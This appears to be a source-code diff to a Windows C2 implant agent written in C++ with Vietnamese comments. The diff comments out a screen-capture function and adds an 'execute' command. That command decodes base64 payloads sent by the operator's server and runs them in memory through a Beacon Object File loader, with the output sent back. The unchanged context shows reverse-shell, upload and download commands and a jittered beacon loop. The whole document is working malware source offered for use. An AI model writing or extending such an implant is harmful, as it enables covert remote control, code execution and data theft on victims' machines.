@@ -12,16 +12,18 @@
 #include "crypt.h"
 #include <cstdio>
 #include <fstream>
-#include <gdiplus.h>
+// #include <gdiplus.h>
 #include <thread>
 #pragma comment(lib, "Ws2_32.lib")
-#pragma comment(lib, "gdiplus.lib")
+// #pragma comment(lib, "gdiplus.lib")
 namespace fs = std::filesystem;
 using namespace std;
 using json = nlohmann::json;
 #include <psapi.h> 
 #include "main.h"
 #include "download.h"
+#include "BeaconPacker.h"
+#include "BofLoader.h"
 #define BUFFER_SIZE 25*1024*1024
 
 std::string generate_random_string(int length);
@@ -31,101 +33,101 @@ bool should_terminate = false;
 string enc_key = generate_random_string(32);
 Downloader *downloader = new Downloader(0x49000);
 
-using namespace Gdiplus;
+// using namespace Gdiplus;
 
 
 
-int GetEncoderClsid(const WCHAR* format, CLSID* pClsid) {
-    UINT num = 0, size = 0;
-    GetImageEncodersSize(&num, &size);
-    if (size == 0) return -1;
+// int GetEncoderClsid(const WCHAR* format, CLSID* pClsid) {
+//     UINT num = 0, size = 0;
+//     GetImageEncodersSize(&num, &size);
+//     if (size == 0) return -1;
     
-    ImageCodecInfo* pImageCodecInfo = (ImageCodecInfo*)(malloc(size));
-    if (pImageCodecInfo == NULL) return -1;
+//     ImageCodecInfo* pImageCodecInfo = (ImageCodecInfo*)(malloc(size));
+//     if (pImageCodecInfo == NULL) return -1;
     
-    GetImageEncoders(num, size, pImageCodecInfo);
-    for (UINT j = 0; j < num; ++j) {
-        if (wcscmp(pImageCodecInfo[j].MimeType, format) == 0) {
-            *pClsid = pImageCodecInfo[j].Clsid;
-            free(pImageCodecInfo);
-            return j;
-        }
-    }
-    free(pImageCodecInfo);
-    return -1;
-}
+//     GetImageEncoders(num, size, pImageCodecInfo);
+//     for (UINT j = 0; j < num; ++j) {
+//         if (wcscmp(pImageCodecInfo[j].MimeType, format) == 0) {
+//             *pClsid = pImageCodecInfo[j].Clsid;
+//             free(pImageCodecInfo);
+//             return j;
+//         }
+//     }
+//     free(pImageCodecInfo);
+//     return -1;
+// }
 
-std::string CaptureScreenToJpeg() {
-    std::string imgString = "";
+// std::string CaptureScreenToJpeg() {
+//     std::string imgString = "";
     
-    GdiplusStartupInput gdiplusStartupInput;
-    ULONG_PTR gdiplusToken;
-    Status gdiStatus = GdiplusStartup(&gdiplusToken, &gdiplusStartupInput, NULL);
-    if (gdiStatus != Ok) {
-        std::cerr << "Loi: Khong the khoi tao GDI+!" << std::endl;
-        return "";
-    }
+//     GdiplusStartupInput gdiplusStartupInput;
+//     ULONG_PTR gdiplusToken;
+//     Status gdiStatus = GdiplusStartup(&gdiplusToken, &gdiplusStartupInput, NULL);
+//     if (gdiStatus != Ok) {
+//         std::cerr << "Loi: Khong the khoi tao GDI+!" << std::endl;
+//         return "";
+//     }
 
-    int width = GetSystemMetrics(SM_CXSCREEN);
-    int height = GetSystemMetrics(SM_CYSCREEN);
+//     int width = GetSystemMetrics(SM_CXSCREEN);
+//     int height = GetSystemMetrics(SM_CYSCREEN);
 
-    HDC hdcScreen = GetDC(NULL);
-    if (!hdcScreen) {
-        GdiplusShutdown(gdiplusToken);
-        return "";
-    }
+//     HDC hdcScreen = GetDC(NULL);
+//     if (!hdcScreen) {
+//         GdiplusShutdown(gdiplusToken);
+//         return "";
+//     }
     
-    HDC hdcMem = CreateCompatibleDC(hdcScreen);
-    HBITMAP hBitmap = CreateCompatibleBitmap(hdcScreen, width, height);
+//     HDC hdcMem = CreateCompatibleDC(hdcScreen);
+//     HBITMAP hBitmap = CreateCompatibleBitmap(hdcScreen, width, height);
     
-    if (!hdcMem || !hBitmap) {
-        if (hBitmap) DeleteObject(hBitmap);
-        if (hdcMem) DeleteDC(hdcMem);
-        ReleaseDC(NULL, hdcScreen);
-        GdiplusShutdown(gdiplusToken);
-        return "";
-    }
+//     if (!hdcMem || !hBitmap) {
+//         if (hBitmap) DeleteObject(hBitmap);
+//         if (hdcMem) DeleteDC(hdcMem);
+//         ReleaseDC(NULL, hdcScreen);
+//         GdiplusShutdown(gdiplusToken);
+//         return "";
+//     }
 
-    HGDIOBJ hOld = SelectObject(hdcMem, hBitmap);
-    BitBlt(hdcMem, 0, 0, width, height, hdcScreen, 0, 0, SRCCOPY);
+//     HGDIOBJ hOld = SelectObject(hdcMem, hBitmap);
+//     BitBlt(hdcMem, 0, 0, width, height, hdcScreen, 0, 0, SRCCOPY);
 
-    // 2. Kiểm tra việc tạo đối tượng Bitmap
-    Bitmap* bmp = new Bitmap(hBitmap, NULL);
-    if (bmp && bmp->GetLastStatus() == Ok) {
-        CLSID clsid;
-        int encoderStatus = GetEncoderClsid(L"image/jpeg", &clsid);
+//     // 2. Kiểm tra việc tạo đối tượng Bitmap
+//     Bitmap* bmp = new Bitmap(hBitmap, NULL);
+//     if (bmp && bmp->GetLastStatus() == Ok) {
+//         CLSID clsid;
+//         int encoderStatus = GetEncoderClsid(L"image/jpeg", &clsid);
         
-        if (encoderStatus != -1) {
-            IStream* pStream = NULL;
-            if (CreateStreamOnHGlobal(NULL, TRUE, &pStream) == S_OK && pStream != NULL) {
-                if (bmp->Save(pStream, &clsid, NULL) == S_OK) {
-                    HGLOBAL hg = NULL;
-                    if (GetHGlobalFromStream(pStream, &hg) == S_OK && hg != NULL) {
-                        size_t bufSize = GlobalSize(hg);
-                        char* pData = (char*)GlobalLock(hg);
-                        if (pData) {
-                            imgString.assign(pData, bufSize); 
-                            GlobalUnlock(hg);
-                        }
-                    }
-                }
-                pStream->Release(); 
-            }
-        }
-        delete bmp;
-    } else {
-        if (bmp) delete bmp;
-    }
+//         if (encoderStatus != -1) {
+//             IStream* pStream = NULL;
+//             if (CreateStreamOnHGlobal(NULL, TRUE, &pStream) == S_OK && pStream != NULL) {
+//                 if (bmp->Save(pStream, &clsid, NULL) == S_OK) {
+//                     HGLOBAL hg = NULL;
+//                     if (GetHGlobalFromStream(pStream, &hg) == S_OK && hg != NULL) {
+//                         size_t bufSize = GlobalSize(hg);
+//                         char* pData = (char*)GlobalLock(hg);
+//                         if (pData) {
+//                             imgString.assign(pData, bufSize); 
+//                             GlobalUnlock(hg);
+//                         }
+//                     }
+//                 }
+//                 pStream->Release(); 
+//             }
+//         }
+//         delete bmp;
+//     } else {
+//         if (bmp) delete bmp;
+//     }
 
-    SelectObject(hdcMem, hOld);
-    DeleteObject(hBitmap);
-    DeleteDC(hdcMem);
-    ReleaseDC(NULL, hdcScreen);
+//     SelectObject(hdcMem, hOld);
+//     DeleteObject(hBitmap);
+//     DeleteDC(hdcMem);
+//     ReleaseDC(NULL, hdcScreen);
 
-    GdiplusShutdown(gdiplusToken);
+//     GdiplusShutdown(gdiplusToken);
 
-    return imgString;
-}
+//     return imgString;
+// }
 
 std::string win_base64_encode(const std::string& in) {
     std::string out;
@@ -178,22 +180,22 @@ json cmd_upload(const json& task) {
     return result;
 }
 
-json cmd_screenshot(const json& task) {
-    json result = json::array(); 
-    json sub_result;
+// json cmd_screenshot(const json& task) {
+//     json result = json::array(); 
+//     json sub_result;
 
-    sub_result["command"] = "screenshot";
-    string bytes = CaptureScreenToJpeg();
-    string bytes_encode = win_base64_encode(bytes);
-    sub_result["bytes"] = bytes_encode;
-    json task_data;
-    task_data["task_id"] = task["task_id"];
-    task_data["output"]  = sub_result.dump();
+//     sub_result["command"] = "screenshot";
+//     string bytes = CaptureScreenToJpeg();
+//     string bytes_encode = win_base64_encode(bytes);
+//     sub_result["bytes"] = bytes_encode;
+//     json task_data;
+//     task_data["task_id"] = task["task_id"];
+//     task_data["output"]  = sub_result.dump();
 
-    result.push_back(task_data); 
+//     result.push_back(task_data); 
 
-    return result;
-}
+//     return result;
+// }
 
 
 json cmd_cp(const json& task) {
@@ -402,6 +404,29 @@ json cmd_revshell(const json& task) {
     return result;
 }
 
+
+// void cmd_execute(const json& task, json* result) {
+//     // json result = json::array(); 
+//     json sub_result;
+
+//     sub_result["command"] = "execute bof successfully";
+    
+//     // char cwd[MAX_PATH]; 
+    
+//     // if (GetCurrentDirectoryA(MAX_PATH, cwd) != 0) {
+//     //     sub_result["path"] = std::string(cwd);
+//     // } else {
+//     //     sub_result["path"] = "unknown";
+//     // }
+
+//     json task_data;
+//     task_data["task_id"] = task["task_id"];
+//     task_data["output"]  = sub_result.dump();
+
+//     result->push_back(task_data); 
+//     // cout << "RESULT COMMAND: " << result->dump() << endl;
+//     // return result;
+// }
 
 
 void cmd_pwd(const json& task, json* result) {
@@ -858,7 +883,7 @@ DWORD WINAPI main_agent(LPVOID lpParam)
     };
     string beat = config.agent_watermark + generate_random_string(10);
 
-    int sleep_time = 1;
+    int sleep_time = 3;
     int jitter_percent = 10;
     json init;
     init["hostname"] = get_hostname();
@@ -901,6 +926,39 @@ DWORD WINAPI main_agent(LPVOID lpParam)
             else if (command == "download")
             {
                 cmd_download(j["tasks"][0], &result);
+            }
+            else if (command == "execute")
+            {
+                string base64_content = j["tasks"][0]["bytes"];
+                string decoded_bytes = base64_decode(base64_content);
+                string param_content = j["tasks"][0]["param_data"];
+                cout << "Before decode: " << param_content << endl;
+                string param_decoded = base64_decode(param_content);
+                cout << "After decode: " << param_decoded << endl;
+                std::vector<uint8_t> decoded_vec(decoded_bytes.begin(), decoded_bytes.end());
+                std::vector<uint8_t> param_vec(param_decoded.begin(), param_decoded.end());
+                BofLoader loader;
+                loader.SetOutputCallback([&j, &result](int type, const std::string& output) {
+                    // std::cout << "[+][BOF Output - Type " << type << "]: " << output << std::endl;
+                    json sub_result;
+                    sub_result["command"] = "execute-bof";
+                    // sub_result["status"] = "success"
+                    sub_result["type"] = type;
+                    sub_result["out"] = output;                    
+                    
+                    json task_data;
+                    task_data["task_id"] = j["tasks"][0]["task_id"]; // Giờ đã có thể dùng 'j'
+                    task_data["output"]  = sub_result.dump();
+
+                    result.push_back(task_data);                    // Giờ đã có thể dùng 'result'
+                });
+
+                std::cout << "[*] Dang thuc thi BOF trong bo nho..." << std::endl;
+                if (loader.Run(decoded_vec, "go", param_vec)) {
+                    std::cout << "[+] Thuc thi BOF hoan tat thanh cong!" << std::endl;
+                } else {
+                    std::cerr << "[-] Co loi xa ra trong qua trinh thuc thi BOF." << std::endl;
+                }
             }
             // else if (command == "cd")
             // else if (command == "cd")
